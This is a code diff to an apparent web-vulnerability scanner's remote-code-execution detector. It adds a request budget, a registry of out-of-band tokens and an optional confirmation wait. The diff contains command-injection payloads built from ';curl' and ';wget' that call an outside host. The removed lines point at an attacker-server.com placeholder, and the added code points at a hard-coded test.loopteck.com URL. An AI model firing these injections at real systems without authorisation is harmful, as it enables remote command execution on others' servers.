@@ -5,6 +5,7 @@ import uuid
 import random
 from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
 
+from core.oob.oob_registry import registry
 from core.models import Finding
 from core.validator import validate_finding
 from core.scoring import get_base_score, calculate_risk
@@ -93,14 +94,14 @@ class RCEDetector:
             return findings
 
         # ------------------------------------------------------
-        # 🔥 NEW: INTERNAL REQUEST CAP (SAFE ADDITIVE)
+        # SAFE ADDITIVE: INTERNAL REQUEST CAP PER URL
         # ------------------------------------------------------
-        max_requests = 60   # safe cap per URL
+        MAX_REQUESTS = 60
         request_count = 0
 
         def safe_get(u):
             nonlocal request_count
-            if request_count >= max_requests:
+            if request_count >= MAX_REQUESTS:
                 return None
             request_count += 1
             return self.request_engine.get(u)
@@ -109,14 +110,29 @@ class RCEDetector:
 
         baseline_response = safe_get(url)
         if baseline_response is None:
-            return findings
+            return findings  # always a list
+
+        # ------------------------------------------------------
+        # OOB Settings (SAFE + DOES NOT REMOVE CONFIRM LOGIC)
+        # ------------------------------------------------------
+        # IMPORTANT: change this to your listener-accessible IP from victim perspective
+        OOB_BASE_URL = "http://test.loopteck.com/oob.php"
+        
+        # Non-blocking by default. If you want a short confirmation window, set to 6.
+        CONFIRM_WAIT_SECONDS = 0   # <-- set to 6 to wait up to 6 seconds
+
+        # ------------------------------------------------------
 
         for param in params:
+
+            # Stop early if budget exhausted
+            if request_count >= MAX_REQUESTS:
+                break
 
             marker = "RCE" + uuid.uuid4().hex[:6]
 
             # ==========================================================
-            # 1️⃣ Echo-Based RCE
+            # 1️⃣ Echo-Based RCE (STRICT CONFIRMATION)
             # ==========================================================
 
             echo_payloads = [
@@ -138,7 +154,7 @@ class RCEDetector:
 
                     response = safe_get(injected)
                     if response is None:
-                        return findings
+                        break
 
                     body = response.get("body", "")
                     baseline_body = baseline_response.get("body", "")
@@ -169,12 +185,13 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
+
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 2️⃣ Time-Based Linux RCE
+            # 2️⃣ Time-Based Linux RCE (STRICT TIMING + ANOMALY)
             # ==========================================================
 
             linux_payloads = [
@@ -196,7 +213,7 @@ class RCEDetector:
                     start = time.time()
                     response = safe_get(injected)
                     if response is None:
-                        return findings
+                        break
 
                     elapsed = time.time() - start
                     anomaly = self._anomaly_score(baseline_response, response)
@@ -216,12 +233,13 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
+
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 3️⃣ Time-Based Windows RCE
+            # 3️⃣ Time-Based Windows RCE (STRICT TIMING + ANOMALY)
             # ==========================================================
 
             windows_payloads = [
@@ -242,7 +260,7 @@ class RCEDetector:
                     start = time.time()
                     response = safe_get(injected)
                     if response is None:
-                        return findings
+                        break
 
                     elapsed = time.time() - start
                     anomaly = self._anomaly_score(baseline_response, response)
@@ -262,28 +280,27 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
+
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 4️⃣ Blind OOB Attempt (STABLE + BOUNDED)
+            # 4️⃣ Blind OOB Attempt (LOG ATTEMPT + OPTIONAL CONFIRM)
             # ==========================================================
 
+            # Stop if budget exhausted
+            if request_count >= MAX_REQUESTS:
+                break
+
             token = uuid.uuid4().hex[:8]
-            oob_domain = f"https://{token}.attacker-server.com"
+            oob_url = f"{OOB_BASE_URL}/{token}"
 
-            oob_payloads = [
-                f";curl {oob_domain}",
-                f"&& curl {oob_domain}",
-                f";wget {oob_domain}",
-                f"&& wget {oob_domain}"
-            ]
+            # Register token before injection
+            registry.register(token, timeout=60)
 
-            # 🔒 Limit to 1 base payload per parameter
-            base_payload = oob_payloads[0]
-
-            # 🔒 Limit mutation count to prevent explosion
+            # Limit payloads to reduce request explosion
+            base_payload = f";curl {oob_url}"
             variants = [base_payload] + self._mutate(base_payload)[:2]
 
             for variant in variants:
@@ -294,10 +311,9 @@ class RCEDetector:
 
                 response = safe_get(injected)
                 if response is None:
-                    return findings
+                    break
 
-                # Blind OOB cannot confirm directly,
-                # so we register attempt once and stop.
+                # Always log the attempt (non-blocking)
                 base = get_base_score("high")
                 conf = 0.75
                 risk = calculate_risk(base, conf)
@@ -311,4 +327,29 @@ class RCEDetector:
                     risk_score=risk
                 )))
 
-                break  # only one OOB attempt per param
+                # OPTIONAL: short confirm window (kept, not removed)
+                if CONFIRM_WAIT_SECONDS > 0:
+                    confirmed = False
+                    for _ in range(CONFIRM_WAIT_SECONDS):
+                        if registry.is_confirmed(token):
+                            confirmed = True
+                            break
+                        time.sleep(1)
+
+                    if confirmed:
+                        base = get_base_score("critical")
+                        conf = 0.99
+                        risk = calculate_risk(base, conf)
+
+                        findings.append(validate_finding(Finding(
+                            vuln_type="rce_oob_confirmed",
+                            severity="critical",
+                            parameter=param,
+                            url=injected,
+                            confidence=conf,
+                            risk_score=risk
+                        )))
+
+                break  # only one OOB injection per param
+
+        return findings
